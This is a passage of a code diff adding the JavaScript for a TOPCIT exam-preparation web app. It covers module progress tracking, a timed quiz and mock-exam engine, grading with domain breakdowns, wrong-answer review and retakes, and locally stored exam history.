+        state.reviewedModules.push(moduleId);
+      } else {
+        state.reviewedModules.splice(idx, 1);
+      }
+      localStorage.setItem(STORAGE_KEYS.REVIEWED, JSON.stringify(state.reviewedModules));
+      updateReadinessUI();
+      renderReviewerModules();
+    }
+
+    function updateReadinessUI() {
+      const total = STUDY_MODULES.length;
+      const done = state.reviewedModules.length;
+      const pct = Math.round((done / total) * 100);
+
+      document.getElementById('readiness-percent').textContent = `${pct}%`;
+      document.getElementById('readiness-bar').style.width = `${pct}%`;
+      document.getElementById('readiness-count').textContent = `${done} / ${total} Modules Reviewed`;
+
+      // Update per-domain sidebar badges
+      ['SD', 'DB', 'SEC', 'BIZ', 'INT'].forEach(dom => {
+        const domTotal = STUDY_MODULES.filter(m => m.domain === dom).length;
+        const domDone = STUDY_MODULES.filter(m => m.domain === dom && state.reviewedModules.includes(m.id)).length;
+        const badge = document.getElementById(`badge-${dom}`);
+        if (badge) {
+          badge.textContent = `${domDone}/${domTotal}`;
+          badge.classList.toggle('text-emerald-400', domDone === domTotal && domTotal > 0);
+        }
+      });
+    }
+
+    function resetProgressConfirm() {
+      showConfirmModal(
+        "Reset Study Progress?",
+        "This will clear all 'Mark Reviewed' checkboxes across all 18 TOPCIT modules.",
+        () => {
+          state.reviewedModules = [];
+          localStorage.setItem(STORAGE_KEYS.REVIEWED, '[]');
+          updateReadinessUI();
+          renderReviewerModules();
+        }
+      );
+    }
+
+    /* ============================================================================
+       7. INTERACTIVE QUIZ & MOCK EXAM ENGINE
+    ============================================================================ */
+    function shuffleArray(arr) {
+      const copy = [...arr];
+      for (let i = copy.length - 1; i > 0; i--) {
+        const j = Math.floor(Math.random() * (i + 1));
+        [copy[i], copy[j]] = [copy[j], copy[i]];
+      }
+      return copy;
+    }
+
+    function startQuiz(domainCode, useTimer, customQuestionList = null) {
+      clearInterval(state.quiz.timerInterval);
+
+      let selectedQuestions = customQuestionList
+        ? [...customQuestionList]
+        : domainCode === 'ALL'
+          ? shuffleArray(QUESTION_BANK)
+          : shuffleArray(QUESTION_BANK.filter(q => q.domain === domainCode));
+
+      const domainTitles = {
+        ALL: 'Full TOPCIT 2026 Mock Exam (All Domains)',
+        SD: 'Domain 1 Quiz: Software Development',
+        DB: 'Domain 2 Quiz: Database & Data Science',
+        SEC: 'Domain 3 Quiz: Network & Information Security',
+        BIZ: 'Domain 4 Quiz: IT Business & Management',
+        INT: 'Domain 5 Quiz: Integrative Case Scenarios',
+        RETAKE: 'Targeted Mastery: Wrong Answers Retake'
+      };
+
+      state.quiz = {
+        active: true,
+        title: domainTitles[domainCode] || 'TOPCIT Practice Quiz',
+        domain: domainCode,
+        questions: selectedQuestions,
+        userAnswers: {},
+        currentIndex: 0,
+        timed: useTimer,
+        timerSeconds: useTimer ? 45 * 60 : 0,
+        timerInterval: null
+      };
+
+      document.getElementById('quiz-mode-badge').textContent = state.quiz.title;
+      const timerBox = document.getElementById('quiz-timer-box');
+      if (useTimer) {
+        timerBox.classList.remove('hidden');
+        updateTimerDisplay();
+        state.quiz.timerInterval = setInterval(() => {
+          state.quiz.timerSeconds--;
+          updateTimerDisplay();
+          if (state.quiz.timerSeconds <= 0) {
+            clearInterval(state.quiz.timerInterval);
+            submitQuiz(true);
+          }
+        }, 1000);
+      } else {
+        timerBox.classList.add('hidden');
+      }
+
+      switchMainView('quiz-active');
+      renderActiveQuestion();
+    }
+
+    function updateTimerDisplay() {
+      const mins = Math.floor(state.quiz.timerSeconds / 60);
+      const secs = state.quiz.timerSeconds % 60;
+      document.getElementById('quiz-timer-display').textContent =
+        `${String(mins).padStart(2, '0')}:${String(secs).padStart(2, '0')}`;
+    }
+
+    function renderActiveQuestion() {
+      const { questions, currentIndex, userAnswers } = state.quiz;
+      const q = questions[currentIndex];
+      const total = questions.length;
+
+      document.getElementById('quiz-progress-label').textContent = `Question ${currentIndex + 1} of ${total}`;
+      const answeredCount = Object.keys(userAnswers).length;
+      document.getElementById('quiz-progress-bar').style.width = `${Math.round(((currentIndex + 1) / total) * 100)}%`;
+
+      // Render Question Number Palette
+      const palette = document.getElementById('question-palette');
+      palette.innerHTML = questions.map((_, idx) => {
+        const isCurrent = idx === currentIndex;
+        const isAnswered = userAnswers[idx] !== undefined;
+        let classes = 'w-8 h-8 rounded-lg text-xs font-bold transition flex items-center justify-center ';
+        if (isCurrent) {
+          classes += 'bg-blue-600 text-white ring-2 ring-blue-400';
+        } else if (isAnswered) {
+          classes += 'bg-emerald-100 dark:bg-emerald-950 text-emerald-700 dark:text-emerald-300 border border-emerald-300 dark:border-emerald-800';
+        } else {
+          classes += 'bg-slate-100 dark:bg-slate-800 text-slate-600 dark:text-slate-400 hover:bg-slate-200';
+        }
+        return `<button onclick="jumpToQuestion(${idx})" class="${classes}">${idx + 1}</button>`;
+      }).join('');
+
+      // Render Question & Choices
+      const letters = ['A', 'B', 'C', 'D'];
+      const selectedOpt = userAnswers[currentIndex];
+
+      document.getElementById('question-card').innerHTML = `
+        <div class="flex flex-wrap items-center justify-between gap-2">
+          <span class="px-2.5 py-1 rounded-lg text-xs font-bold bg-slate-100 dark:bg-slate-800 text-slate-700 dark:text-slate-300">
+            ${q.domainLabel} • ${q.difficulty}
+          </span>
+          <span class="text-xs text-slate-400 font-mono">Answered: ${answeredCount}/${total}</span>
+        </div>
+        <div class="text-base sm:text-lg font-bold leading-relaxed whitespace-pre-line">${escapeHTML(q.question)}</div>
+        <div class="space-y-3">
+          ${q.options.map((optText, optIdx) => {
+            const isSelected = selectedOpt === optIdx;
+            return `
+              <button onclick="selectOption(${optIdx})"
+                class="w-full text-left p-4 rounded-xl border-2 transition flex items-start gap-3.5 ${isSelected
+                  ? 'border-blue-600 bg-blue-50/70 dark:bg-blue-950/40 shadow-xs'
+                  : 'border-slate-200 dark:border-slate-800 hover:border-blue-400 dark:hover:border-blue-700 bg-slate-50/50 dark:bg-slate-800/30'}">
+                <span class="w-7 h-7 rounded-lg shrink-0 flex items-center justify-center text-xs font-extrabold ${isSelected ? 'bg-blue-600 text-white' : 'bg-slate-200 dark:bg-slate-700 text-slate-700 dark:text-slate-200'}">
+                  ${letters[optIdx]}
+                </span>
+                <span class="text-sm font-medium pt-0.5 leading-snug">${escapeHTML(optText)}</span>
+              </button>
+            `;
+          }).join('')}
+        </div>
+      `;
+
+      document.getElementById('prev-q-btn').disabled = currentIndex === 0;
+      document.getElementById('next-q-btn').classList.toggle('hidden', currentIndex === total - 1);
+    }
+
+    function selectOption(optIdx) {
+      state.quiz.userAnswers[state.quiz.currentIndex] = optIdx;
+      renderActiveQuestion();
+    }
+
+    function navigateQuestion(delta) {
+      const next = state.quiz.currentIndex + delta;
+      if (next >= 0 && next < state.quiz.questions.length) {
+        state.quiz.currentIndex = next;
+        renderActiveQuestion();
+      }
+    }
+
+    function jumpToQuestion(idx) {
+      state.quiz.currentIndex = idx;
+      renderActiveQuestion();
+    }
+
+    function confirmQuitQuiz() {
+      showConfirmModal(
+        "Exit Current Quiz?",
+        "Your current quiz progress will not be graded or saved.",
+        () => {
+          clearInterval(state.quiz.timerInterval);
+          state.quiz.active = false;
+          switchMainView('quiz-setup');
+        }
+      );
+    }
+
+    /* ============================================================================
+       8. GRADING & POST-QUIZ DIAGNOSTIC WRONG-ANSWER ENGINE
+    ============================================================================ */
+    function submitQuiz(autoSubmitted = false) {
+      const total = state.quiz.questions.length;
+      const answered = Object.keys(state.quiz.userAnswers).length;
+
+      const finalizeGrading = () => {
+        clearInterval(state.quiz.timerInterval);
+        state.quiz.active = false;
+
+        let correctCount = 0;
+        const domainStats = {}; // { SD: { correct: 0, total: 0, label: '...' } }
+        const detailedItems = [];
+
+        state.quiz.questions.forEach((q, idx) => {
+          const picked = state.quiz.userAnswers[idx];
+          const isCorrect = picked === q.correctIndex;
+          if (isCorrect) correctCount++;
+
+          if (!domainStats[q.domain]) {
+            domainStats[q.domain] = { correct: 0, total: 0, label: q.domainLabel };
+          }
+          domainStats[q.domain].total++;
+          if (isCorrect) domainStats[q.domain].correct++;
+
+          detailedItems.push({
+            questionObj: q,
+            userChoiceIndex: picked,
+            isCorrect
+          });
+        });
+
+        const scorePct = Math.round((correctCount / total) * 100);
+        const resultRecord = {
+          id: Date.now(),
+          date: new Date().toLocaleString(),
+          title: state.quiz.title,
+          correctCount,
+          total,
+          scorePct,
+          domainStats,
+          detailedItems
+        };
+
+        state.lastQuizResult = resultRecord;
+        state.examHistory.unshift(resultRecord);
+        if (state.examHistory.length > 25) state.examHistory.pop();
+        localStorage.setItem(STORAGE_KEYS.HISTORY, JSON.stringify(state.examHistory));
+
+        renderResultsScreen(resultRecord);
+        switchMainView('quiz-results');
+      };
+
+      if (!autoSubmitted && answered < total) {
+        showConfirmModal(
+          "Unanswered Questions Remaining",
+          `You have answered ${answered} out of ${total} questions. Unanswered items will be marked incorrect. Submit anyway?`,
+          finalizeGrading
+        );
+      } else {
+        finalizeGrading();
+      }
+    }
+
+    function renderResultsScreen(result) {
+      const { correctCount, total, scorePct, domainStats, detailedItems } = result;
+      const wrongCount = total - correctCount;
+
+      // TOPCIT Level Benchmark Estimation
+      let levelBadge = "Level 1 (Foundational)";
+      let levelColor = "text-rose-500";
+      if (scorePct >= 85) { levelBadge = "Level 4–5 (Expert / Master Competency)"; levelColor = "text-emerald-500"; }
+      else if (scorePct >= 70) { levelBadge = "Level 3 (Practical Specialist Ready)"; levelColor = "text-blue-500"; }
+      else if (scorePct >= 50) { levelBadge = "Level 2 (Developing Practitioner)"; levelColor = "text-amber-500"; }
+
+      document.getElementById('results-summary-card').innerHTML = `
+        <div class="flex flex-col lg:flex-row lg:items-center justify-between gap-6">
+          <div class="space-y-2">
+            <span class="text-xs font-bold uppercase tracking-wider text-blue-600 dark:text-blue-400">Diagnostic Scorecard</span>
+            <h2 class="text-2xl sm:text-3xl font-extrabold">${result.title}</h2>
+            <p class="text-sm font-semibold ${levelColor}"><i class="fa-solid fa-award mr-1.5"></i>Estimated TOPCIT Readiness: ${levelBadge}</p>
+          </div>
+          <div class="flex items-center gap-5 bg-slate-50 dark:bg-slate-800/70 p-4 rounded-2xl border border-slate-200 dark:border-slate-700">
+            <div class="text-center px-3">
+              <div class="text-3xl sm:text-4xl font-extrabold text-blue-600 dark:text-blue-400">${scorePct}%</div>
+              <div class="text-xs text-slate-500 font-medium">Final Score</div>
+            </div>
+            <div class="h-10 w-px bg-slate-200 dark:bg-slate-700"></div>
+            <div class="text-xs space-y-1">
+              <div class="text-emerald-600 dark:text-emerald-400 font-bold"><i class="fa-solid fa-check mr-1"></i> ${correctCount} Correct</div>
+              <div class="text-rose-600 dark:text-rose-400 font-bold"><i class="fa-solid fa-xmark mr-1"></i> ${wrongCount} Incorrect</div>
+              <div class="text-slate-500">${total} Total Items</div>
+            </div>
+          </div>
+        </div>
+
+        <!-- Domain Breakdown Bars -->
+        <div class="mt-6 pt-6 border-t border-slate-200 dark:border-slate-800">
+          <h4 class="text-xs font-bold uppercase tracking-wider text-slate-500 mb-3">Competency Domain Breakdown</h4>
+          <div class="grid grid-cols-1 sm:grid-cols-2 lg:grid-cols-3 gap-3">
+            ${Object.entries(domainStats).map(([domKey, stat]) => {
+              const domPct = Math.round((stat.correct / stat.total) * 100);
+              const barColor = domPct >= 75 ? 'bg-emerald-500' : domPct >= 50 ? 'bg-amber-500' : 'bg-rose-500';
+              return `
+                <div class="p-3.5 rounded-xl bg-slate-50 dark:bg-slate-800/50 border border-slate-200 dark:border-slate-800">
+                  <div class="flex justify-between text-xs font-bold mb-1.5">
+                    <span>${stat.label}</span>
+                    <span>${stat.correct}/${stat.total} (${domPct}%)</span>
+                  </div>
+                  <div class="w-full h-2 bg-slate-200 dark:bg-slate-700 rounded-full overflow-hidden">
+                    <div class="h-full ${barColor}" style="width: ${domPct}%"></div>
+                  </div>
+                </div>
+              `;
+            }).join('')}
+          </div>
+        </div>
+      `;
+
+      const retakeBtn = document.getElementById('retake-wrong-btn');
+      retakeBtn.classList.toggle('hidden', wrongCount === 0);
+
+      // Default to showing Wrong Answers first if any exist so the student learns immediately
+      filterResultsView(wrongCount > 0 ? 'WRONG' : 'ALL');
+    }
+
+    function filterResultsView(filterMode) {
+      document.querySelectorAll('.res-filter-btn').forEach(btn => {
+        btn.classList.remove('bg-blue-600', 'text-white');
+        btn.classList.add('bg-slate-100', 'dark:bg-slate-800');
+      });
+      const activeBtn = document.getElementById(`res-filter-${filterMode}`);
+      if (activeBtn) {
+        activeBtn.classList.add('bg-blue-600', 'text-white');
+        activeBtn.classList.remove('bg-slate-100', 'dark:bg-slate-800');
+      }
+
+      const listContainer = document.getElementById('results-breakdown-list');
+      const items = state.lastQuizResult.detailedItems.filter(item => {
+        if (filterMode === 'WRONG') return !item.isCorrect;
+        if (filterMode === 'CORRECT') return item.isCorrect;
+        return true;
+      });
+
+      if (items.length === 0) {
+        listContainer.innerHTML = `
+          <div class="bg-white dark:bg-slate-900 rounded-2xl p-8 text-center border border-slate-200 dark:border-slate-800">
+            <i class="fa-solid fa-trophy text-3xl text-emerald-500 mb-2"></i>
+            <h3 class="font-bold text-lg">No items in this filter view!</h3>
+            <p class="text-xs text-slate-500 mt-1">Switch filter tabs above to inspect other questions.</p>
+          </div>
+        `;
+        return;
+      }
+
+      const letters = ['A', 'B', 'C', 'D'];
+      listContainer.innerHTML = items.map((item, idx) => {
+        const q = item.questionObj;
+        const userIdx = item.userChoiceIndex;
+        const hasAnswered = userIdx !== undefined;
+        const userChoiceText = hasAnswered ? `${letters[userIdx]}. ${q.options[userIdx]}` : "No answer selected (Unanswered)";
+        const correctChoiceText = `${letters[q.correctIndex]}. ${q.options[q.correctIndex]}`;
+        const specificWhyWrong = hasAnswered && !item.isCorrect
+          ? q.whyWrong[userIdx]
+          : "You left this question blank before submitting.";
+
+        return `
+          <div class="bg-white dark:bg-slate-900 rounded-2xl p-5 sm:p-6 border-2 ${item.isCorrect ? 'border-emerald-200 dark:border-emerald-900/60' : 'border-rose-300 dark:border-rose-900/70'} shadow-sm space-y-4">
+            <div class="flex flex-wrap items-center justify-between gap-2">
+              <div class="flex items-center gap-2">
+                <span class="px-2.5 py-1 rounded-lg text-xs font-extrabold ${item.isCorrect ? 'bg-emerald-100 text-emerald-700 dark:bg-emerald-950 dark:text-emerald-300' : 'bg-rose-100 text-rose-700 dark:bg-rose-950 dark:text-rose-300'}">
+                  <i class="fa-solid ${item.isCorrect ? 'fa-circle-check' : 'fa-circle-xmark'} mr-1"></i>
+                  ${item.isCorrect ? 'CORRECT' : 'INCORRECT'}
+                </span>
+                <span class="text-xs font-semibold text-slate-500">${q.domainLabel}</span>
+              </div>
+              <button onclick="jumpToModuleCard('${q.moduleId}')" class="px-3 py-1.5 rounded-lg bg-blue-50 dark:bg-blue-950/60 hover:bg-blue-100 text-blue-600 dark:text-blue-300 text-xs font-bold transition flex items-center gap-1.5">
+                <i class="fa-solid fa-book-open"></i> Review Study Notes (${q.moduleId})
+              </button>
+            </div>
+
+            <h4 class="font-bold text-base leading-relaxed whitespace-pre-line">${escapeHTML(q.question)}</h4>
+
+            <div class="grid grid-cols-1 md:grid-cols-2 gap-3 text-xs">
+              <div class="p-3.5 rounded-xl border ${item.isCorrect ? 'bg-emerald-50/70 dark:bg-emerald-950/30 border-emerald-200 dark:border-emerald-800' : 'bg-rose-50/70 dark:bg-rose-950/30 border-rose-200 dark:border-rose-800'}">
+                <span class="font-bold uppercase tracking-wider block mb-1 ${item.isCorrect ? 'text-emerald-700 dark:text-emerald-300' : 'text-rose-700 dark:text-rose-300'}">Your Answer</span>
+                <p class="font-medium leading-snug">${escapeHTML(userChoiceText)}</p>
+              </div>
+              <div class="p-3.5 rounded-xl bg-emerald-50/70 dark:bg-emerald-950/30 border border-emerald-200 dark:border-emerald-800">
+                <span class="font-bold uppercase tracking-wider text-emerald-700 dark:text-emerald-300 block mb-1">Correct Answer</span>
+                <p class="font-medium leading-snug">${escapeHTML(correctChoiceText)}</p>
+              </div>
+            </div>
+
+            ${!item.isCorrect ? `
+              <div class="p-4 rounded-xl bg-rose-50 dark:bg-rose-950/40 border border-rose-200 dark:border-rose-800/80 text-xs space-y-1">
+                <div class="font-extrabold text-rose-700 dark:text-rose-300 uppercase tracking-wider flex items-center gap-1.5">
+                  <i class="fa-solid fa-magnifying-glass-chart"></i> Why Your Selected Option Is Wrong:
+                </div>
+                <p class="text-slate-700 dark:text-slate-200 leading-relaxed">${escapeHTML(specificWhyWrong)}</p>
+              </div>
+            ` : ''}
+
+            <div class="p-4 rounded-xl bg-slate-50 dark:bg-slate-800/70 border border-slate-200 dark:border-slate-700 text-xs space-y-1">
+              <div class="font-extrabold text-blue-600 dark:text-blue-400 uppercase tracking-wider flex items-center gap-1.5">
+                <i class="fa-solid fa-lightbulb"></i> TOPCIT Concept Explanation:
+              </div>
+              <p class="text-slate-700 dark:text-slate-200 leading-relaxed">${escapeHTML(q.explanation)}</p>
+            </div>
+          </div>
+        `;
+      }).join('');
+    }
+
+    function retakeWrongAnswers() {
+      if (!state.lastQuizResult) return;
+      const missedQuestions = state.lastQuizResult.detailedItems
+        .filter(item => !item.isCorrect)
+        .map(item => item.questionObj);
+      if (missedQuestions.length > 0) {
+        startQuiz('RETAKE', false, missedQuestions);
+      }
+    }
+
+    /* ============================================================================
+       9. EXAM HISTORY VIEW
+    ============================================================================ */
+    function renderHistoryView() {
+      const container = document.getElementById('history-container');
+      if (!container) return;
+
+      if (state.examHistory.length === 0) {
+        container.innerHTML = `
+          <div class="p-10 text-center rounded-2xl bg-slate-50 dark:bg-slate-800/40 border border-dashed border-slate-300 dark:border-slate-700">
+            <i class="fa-solid fa-clipboard-list text-3xl text-slate-400 mb-2"></i>
+            <h3 class="font-bold text-base">No exam attempts recorded yet</h3>
+            <p class="text-xs text-slate-500 mt-1 mb-4">Complete a practice quiz or mock exam to generate diagnostic analytics.</p>
+            <button onclick="switchMainView('quiz-setup')" class="px-4 py-2 rounded-xl bg-blue-600 text-white text-xs font-bold">Take Your First Quiz</button>
+          </div>
+        `;
+        return;
+      }
+
+      container.innerHTML = state.examHistory.map((rec, idx) => `
+        <div class="p-4 rounded-xl bg-slate-50 dark:bg-slate-800/50 border border-slate-200 dark:border-slate-800 flex flex-wrap items-center justify-between gap-4">
+          <div>
+            <div class="text-xs text-slate-400 font-mono">${rec.date}</div>
+            <div class="font-bold text-sm sm:text-base mt-0.5">${rec.title}</div>
+          </div>
+          <div class="flex items-center gap-4">
+            <div class="text-right">
+              <div class="text-lg font-extrabold ${rec.scorePct >= 70 ? 'text-emerald-500' : 'text-amber-500'}">${rec.scorePct}%</div>
+              <div class="text-xs text-slate-500">${rec.correctCount}/${rec.total} Correct</div>
+            </div>
+            <button onclick="viewPastResult(${idx})" class="px-3.5 py-2 rounded-xl bg-slate-900 dark:bg-slate-700 hover:bg-blue-600 text-white text-xs font-semibold transition">
+              Inspect Breakdown
+            </button>
+          </div>
+        </div>
+      `).join('');
+    }
+
+    function viewPastResult(historyIndex) {
+      const record = state.examHistory[historyIndex];
+      if (!record) return;
+      state.lastQuizResult = record;
+      renderResultsScreen(record);
+      switchMainView('quiz-results');
+    }
+
+    function clearHistoryConfirm() {
+      showConfirmModal(
+        "Clear Exam History?",
+        "This will permanently delete all saved mock exam scorecards from local storage.",
+        () => {
+          state.examHistory = [];
+          localStorage.setItem(STORAGE_KEYS.HISTORY, '[]');
+          renderHistoryView();
+        }
+      );
+    }
+
+    function escapeHTML(str) {
+      return String(str)
+        .replace(/&/g, '&amp;')
+        .replace(/</g, '&lt;')
+        .replace(/>/g, '&gt;')
+        .replace(/"/g, '&quot;')
+        .replace(/'/g, '&#039;');
+    }
+  </script>
+</body>
+</html>
